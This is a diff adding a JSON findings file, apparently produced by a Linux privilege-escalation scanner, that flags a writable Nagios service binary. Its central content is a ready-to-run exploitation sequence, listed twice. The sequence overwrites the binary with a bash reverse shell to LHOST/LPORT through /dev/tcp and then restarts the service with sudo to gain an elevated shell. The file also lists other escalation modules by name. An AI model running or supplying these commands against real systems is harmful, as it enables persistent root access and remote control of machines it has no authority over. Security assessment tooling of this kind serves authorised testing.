@@ -1,0 +1,80 @@
+{
+  "os": "linux",
+  "total": 1,
+  "findings": [
+    {
+      "type": "service_binary",
+      "severity": "HIGH",
+      "description": "writable binary called by a systemd service",
+      "binary_path": "/usr/local/nagios/bin/npcd",
+      "service": "/lib/systemd/system/nagios.service",
+      "commands": [
+        "cp /usr/local/nagios/bin/npcd /tmp/npcd.bak  # backup original",
+        "echo '#!/bin/bash' > /usr/local/nagios/bin/npcd",
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /usr/local/nagios/bin/npcd",
+        "chmod +x /usr/local/nagios/bin/npcd",
+        "# Restart the service (check sudo -l for restart command):",
+        "sudo systemctl restart /lib/systemd/system/nagios",
+        "# Or wait for the service to restart automatically"
+      ],
+      "primary_command": [
+        "cp /usr/local/nagios/bin/npcd /tmp/npcd.bak  # backup original",
+        "echo '#!/bin/bash' > /usr/local/nagios/bin/npcd",
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /usr/local/nagios/bin/npcd",
+        "chmod +x /usr/local/nagios/bin/npcd",
+        "sudo systemctl restart /lib/systemd/system/nagios"
+      ],
+      "other_commands": [
+        "# Restart the service (check sudo -l for restart command):",
+        "# Or wait for the service to restart automatically"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1543.002 - Systemd Service",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 1,
+    "modules_total": 30,
+    "modules_matched": 2,
+    "modules_without_section": [
+      "sudo",
+      "sudo_cve",
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "writable_cron",
+      "writable_passwd",
+      "shadow_readable",
+      "path_hijack",
+      "groups",
+      "pythonpath",
+      "ld_preload",
+      "nfs",
+      "systemd_service",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "wildcard_injection",
+      "motd_writable",
+      "lxd_group",
+      "docker_group",
+      "tmux_socket",
+      "ssh_keys",
+      "screen_exploit",
+      "writable_cron_d",
+      "writable_exec_script",
+      "kernel_exploit"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
